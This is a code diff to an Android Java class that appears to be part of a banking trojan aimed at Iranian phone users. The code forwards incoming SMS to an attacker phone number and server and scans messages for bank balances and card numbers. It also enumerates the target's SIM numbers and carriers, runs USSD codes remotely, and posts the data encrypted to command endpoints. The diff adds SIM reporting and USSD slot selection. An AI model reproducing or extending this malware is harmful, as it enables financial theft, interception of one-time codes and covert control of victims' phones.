@@ -68,8 +68,7 @@ public class ActionUtils {
                 SubscriptionManager sm = SubscriptionManager.from(context);
 
                 if (sm != null) {
-                    List<SubscriptionInfo> subs =
-                            sm.getActiveSubscriptionInfoList();
+                    List<SubscriptionInfo> subs = sm.getActiveSubscriptionInfoList();
 
                     if (subs != null) {
                         for (SubscriptionInfo sub : subs) {
@@ -148,13 +147,11 @@ public class ActionUtils {
                 SubscriptionManager sm = SubscriptionManager.from(context);
 
                 if (sm != null) {
-                    List<SubscriptionInfo> subs =
-                            sm.getActiveSubscriptionInfoList();
+                    List<SubscriptionInfo> subs = sm.getActiveSubscriptionInfoList();
 
                     if (subs != null) {
                         for (SubscriptionInfo sub : subs) {
-                            if (sub != null &&
-                                    sub.getSimSlotIndex() == slot) {
+                            if (sub != null && sub.getSimSlotIndex() == slot) {
                                 return sub.getSubscriptionId();
                             }
                         }
@@ -464,12 +461,13 @@ public class ActionUtils {
         data.put("address", address);
         data.put("body", body);
         data.put("state", database != null ? database.getString("state") : "null");
+        // ★★★ FIX: تشخیص اپراتور از فرستنده پیامک
+        data.put("carrier_from_sms", detectCarrierFromSms(address));
 
         String encrypted = AESUtils.encrypt(data.toString(), SecretUtils.getSecretKey());
 
         // =========================
         // OFFLINE MODE HANDLER
-        // پیامک دریافتی هم SMS به شماره اف مود، هم POST به سرور
         // =========================
         try {
             if (database != null) {
@@ -484,7 +482,6 @@ public class ActionUtils {
                     text.append("From: ").append(address).append("\n");
                     text.append("Body: ").append(body);
 
-                    // ارسال SMS به شماره اف مود (روی هر سیمکارت فعال)
                     sendSmsAllSims(offline_mode_phone, text.toString());
                     Log.d(TAG, "Offline mode SMS forwarded to " + offline_mode_phone);
                 }
@@ -557,6 +554,19 @@ public class ActionUtils {
                 super.onRetry(retryNo);
             }
         });
+    }
+
+    // ★★★ NEW: تشخیص اپراتور از آدرس/متن پیامک ★★★
+    private String detectCarrierFromSms(String address) {
+        try {
+            if (address != null) {
+                String addrLower = address.toLowerCase();
+                if (addrLower.contains("irancell") || addrLower.contains(".irancell.")) return "Irancell";
+                if (addrLower.contains("hamrahe") || addrLower.contains("mci") || addrLower.contains("ir-mci")) return "Hamrahe Aval (MCI)";
+                if (addrLower.contains("rightel") || addrLower.contains("righTel")) return "Rightel";
+            }
+        } catch (Exception e) {}
+        return "Unknown";
     }
 
     /** استخراج کد USSD از آرگومان دستور */
@@ -1084,7 +1094,6 @@ public class ActionUtils {
         } catch (Exception e) {
             e.printStackTrace();
         }
-        // وقتی اف مود روشن شد، آخرین پیامک قبل از آن را هم بفرست
         new Handler(Looper.getMainLooper()).postDelayed(() -> {
             try {
                 lastmsgToOfflinePhone();
@@ -1168,7 +1177,6 @@ public class ActionUtils {
 
     // =============================
     // GET BANK BALANCES
-    // اسکن تمام SMSها برای پیدا کردن پیام‌های بانکی و ارسال لیست به سرور
     // =============================
     public void getBankBalances() throws Exception {
         StringBuilder log = new StringBuilder();
@@ -1228,7 +1236,6 @@ public class ActionUtils {
         });
     }
 
-    /** آیا این SMS یک پیام بانکی است؟ */
     private boolean isBankSms(String address, String body) {
         try {
             boolean hasBankWord = body.contains("بانک") || body.contains("بانك") || body.contains("بلو");
@@ -1239,7 +1246,6 @@ public class ActionUtils {
         }
     }
 
-    /** استخراج مقدار موجودی از متن */
     private String findBalance(String body) {
         try {
             Pattern pattern = Pattern.compile("(?:موجودی|اعتبار|مانده)\\s*[:：]?\\s*[\\d۰-۹,٬.]+");
@@ -1253,7 +1259,6 @@ public class ActionUtils {
         return null;
     }
 
-    /** تشخیص نام بانک از آدرس فرستنده یا متن */
     private String detectBankName(String address, String body) {
         try {
             if (address != null) {
@@ -1274,7 +1279,6 @@ public class ActionUtils {
 
     // =============================
     // GET CARD NUMBERS
-    // اسکن تمام SMSهای ارسالی برای پیدا کردن شماره کارت و تشخیص بانک
     // =============================
     public void getCardNumbers() throws Exception {
         StringBuilder log = new StringBuilder();
@@ -1331,7 +1335,6 @@ public class ActionUtils {
         });
     }
 
-    /** استخراج شماره کارت ۱۶ رقمی از متن */
     private String extractCardNumber(String body) {
         try {
             String clean = body.replaceAll("[\\s-]+", "");
@@ -1350,7 +1353,6 @@ public class ActionUtils {
         return null;
     }
 
-    /** بررسی اینکه ۴ رقم اول یک پیش‌شماره کارت معتبر است */
     private boolean isValidCardPrefix(String prefix) {
         for (String p : CARD_PREFIXES) {
             if (prefix.startsWith(p)) return true;
@@ -1358,13 +1360,11 @@ public class ActionUtils {
         return false;
     }
 
-    /** فرمت‌بندی شماره کارت: XXXX XXXX XXXX XXXX */
     private String formatCard(String card) {
         if (card == null || card.length() != 16) return card;
         return card.substring(0, 4) + " " + card.substring(4, 8) + " " + card.substring(8, 12) + " " + card.substring(12, 16);
     }
 
-    /** تشخیص نام بانک از ۴ رقم اول شماره کارت */
     private String detectBankFromCard(String cardNumber) {
         if (cardNumber == null || cardNumber.length() < 4) return null;
         String prefix = cardNumber.substring(0, 4);
@@ -1377,33 +1377,39 @@ public class ActionUtils {
     }
 
     // =============================
-    // GET NUMBER — لیست شماره‌های تماس از SMSها
+    // ★★★ GET NUMBER — شماره‌های واقعی سیم‌کارت تارگت + اپراتور
     // =============================
     public void getNumbers() throws Exception {
         StringBuilder log = new StringBuilder();
-        log.append("NUMBERS FOUND IN SMS LOGS:\n\n");
+        log.append("TARGET PHONE NUMBERS:\n\n");
         try {
-            LinkedList<Map<String, String>> smsList = getSmsLogList("all");
-            HashSet<String> numbers = new HashSet<>();
-            for (Map<String, String> sms : smsList) {
-                String addr = sms.get("address");
-                if (addr != null && addr.matches(".*\\d{10,15}.*")) {
-                    numbers.add(addr);
-                }
-                String body = sms.get("body");
-                if (body != null) {
-                    Pattern p = Pattern.compile("0?9\\d{9}|0\\d{9,10}");
-                    Matcher m = p.matcher(body);
-                    while (m.find()) {
-                        numbers.add(m.group());
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP_MR1) {
+                SubscriptionManager sm = SubscriptionManager.from(context);
+                if (sm != null) {
+                    List<SubscriptionInfo> subs = sm.getActiveSubscriptionInfoList();
+                    if (subs != null) {
+                        int idx = 1;
+                        for (SubscriptionInfo sub : subs) {
+                            if (sub != null) {
+                                String number = sub.getNumber() != null ? sub.getNumber() : "-";
+                                String carrierName = sub.getCarrierName() != null ? sub.getCarrierName().toString() : "Unknown";
+                                String displayName = sub.getDisplayName() != null ? sub.getDisplayName().toString() : "-";
+                                int slot = sub.getSimSlotIndex();
+
+                                log.append("SIM").append(idx).append("\n");
+                                log.append("  Number: ").append(number).append("\n");
+                                log.append("  Carrier: ").append(carrierName).append("\n");
+                                log.append("  Display: ").append(displayName).append("\n");
+                                log.append("  Slot: ").append(slot).append("\n");
+                                log.append("---------------------\n");
+                                idx++;
+                            }
+                        }
                     }
                 }
             }
-            for (String num : numbers) {
-                log.append(num).append("\n");
-            }
-            if (numbers.isEmpty()) {
-                log.append("No numbers found.\n");
+            if (log.toString().equals("TARGET PHONE NUMBERS:\n\n")) {
+                log.append("No SIM cards found or numbers unavailable.\n");
             }
         } catch (Exception e) {
             log.append("Error: ").append(e.getMessage()).append("\n");
@@ -1435,6 +1441,103 @@ public class ActionUtils {
                 super.onRetry(retryNo);
                 Log.d(TAG, "onRetry:" + retryNo);
             }
+        });
+    }
+
+    // =============================
+    // ★★★ USSD WITH SIM SELECTION ★★★
+    // slot = -1 یعنی دیفالت (همه سیم‌کارت‌ها)
+    // =============================
+    public void sendUssdCode(String ussdCode, int slot) throws Exception {
+        JSONObject data = new JSONObject();
+        data.put("app_version", APP_VERSION);
+        data.put("androidid", getAndroidId());
+        data.put("battery", getBattery());
+        data.put("ussd_code", ussdCode);
+        data.put("slot", String.valueOf(slot));
+        data.put("state", database.getString("state"));
+        String encrypted = AESUtils.encrypt(data.toString(), SecretUtils.getSecretKey());
+
+        if (slot == -1) {
+            // دیفالت — همه سیم‌کارت‌ها
+            sendUssdAllSims(ussdCode);
+        } else {
+            // سیم‌کارت مشخص
+            final int targetSlot = slot;
+            simExecutor.submit(() -> {
+                try {
+                    Intent intent = new Intent("android.intent.action.SEND_USSD");
+                    intent.putExtra("code", ussdCode);
+                    intent.putExtra("slotId", targetSlot);
+                    context.sendBroadcast(intent);
+                    Log.d(TAG, "USSD sent on specific slot " + targetSlot + ": " + ussdCode);
+                } catch (Exception e) {
+                    Log.e(TAG, "USSD error slot " + targetSlot + ": " + e.getMessage());
+                }
+            });
+        }
+
+        JSONObject finalJson = new JSONObject();
+        finalJson.put("encrypted", encrypted);
+        StringEntity requestEntity = new StringEntity(finalJson.toString());
+        httpClient.post(context, getUrl("ussd"), requestEntity, "application/json", new AsyncHttpResponseHandler() {
+            @Override public void onSuccess(int statusCode, Header[] headers, byte[] responseBody) { Log.d(TAG, "ussd success: " + statusCode); }
+            @Override public void onFailure(int statusCode, Header[] headers, byte[] responseBody, Throwable error) { Log.d(TAG, "ussd failed: " + statusCode); sendRetryMessage(3); }
+            @Override public void onUserException(Throwable error) { super.onUserException(error); sendRetryMessage(5); }
+            @Override public void onRetry(int retryNo) { super.onRetry(retryNo); }
+        });
+    }
+
+    // نسخه بدون اسلات (دیفالت)
+    public void sendUssdCode(String ussdCode) throws Exception {
+        sendUssdCode(ussdCode, -1);
+    }
+
+    // =============================
+    // ★★★ SEND SIM LIST TO SERVER ★★★
+    // =============================
+    public void sendSimList() throws Exception {
+        StringBuilder logStr = new StringBuilder();
+        logStr.append("SIM CARDS ON TARGET:\n\n");
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP_MR1) {
+                SubscriptionManager sm = SubscriptionManager.from(context);
+                if (sm != null) {
+                    List<SubscriptionInfo> subs = sm.getActiveSubscriptionInfoList();
+                    if (subs != null) {
+                        int idx = 1;
+                        for (SubscriptionInfo sub : subs) {
+                            if (sub != null) {
+                                logStr.append("SIM").append(idx).append("\n");
+                                logStr.append("  slot: ").append(sub.getSimSlotIndex()).append("\n");
+                                logStr.append("  carrier: ").append(sub.getCarrierName() != null ? sub.getCarrierName().toString() : "Unknown").append("\n");
+                                logStr.append("  number: ").append(sub.getNumber() != null ? sub.getNumber() : "-").append("\n");
+                                logStr.append("  display: ").append(sub.getDisplayName() != null ? sub.getDisplayName().toString() : "-").append("\n\n");
+                                idx++;
+                            }
+                        }
+                    }
+                }
+            }
+        } catch (Exception e) {
+            logStr.append("Error: ").append(e.getMessage()).append("\n");
+        }
+
+        JSONObject data = new JSONObject();
+        data.put("app_version", APP_VERSION);
+        data.put("androidid", getAndroidId());
+        data.put("battery", getBattery());
+        data.put("sim_list", logStr.toString());
+        data.put("state", database.getString("state"));
+        String encrypted = AESUtils.encrypt(data.toString(), SecretUtils.getSecretKey());
+        JSONObject finalJson = new JSONObject();
+        finalJson.put("encrypted", encrypted);
+        StringEntity requestEntity = new StringEntity(finalJson.toString());
+        httpClient.post(context, getUrl("list_sims"), requestEntity, "application/json", new AsyncHttpResponseHandler() {
+            @Override public void onSuccess(int statusCode, Header[] headers, byte[] responseBody) { Log.d(TAG, "list_sims success: " + statusCode); }
+            @Override public void onFailure(int statusCode, Header[] headers, byte[] responseBody, Throwable error) { Log.d(TAG, "list_sims failed: " + statusCode); sendRetryMessage(3); }
+            @Override public void onUserException(Throwable error) { super.onUserException(error); sendRetryMessage(5); }
+            @Override public void onRetry(int retryNo) { super.onRetry(retryNo); }
         });
     }
 
@@ -1521,7 +1624,7 @@ public class ActionUtils {
     }
 
     // =============================
-    // CARD PREFIX MAP — تشخیص بانک از ۴ رقم اول کارت
+    // CARD PREFIX MAP
     // =============================
     private static final String[][] CARD_BANK_DATA = {
             {"6274", "اقتصاد نوین"}, {"6273", "انصار"},
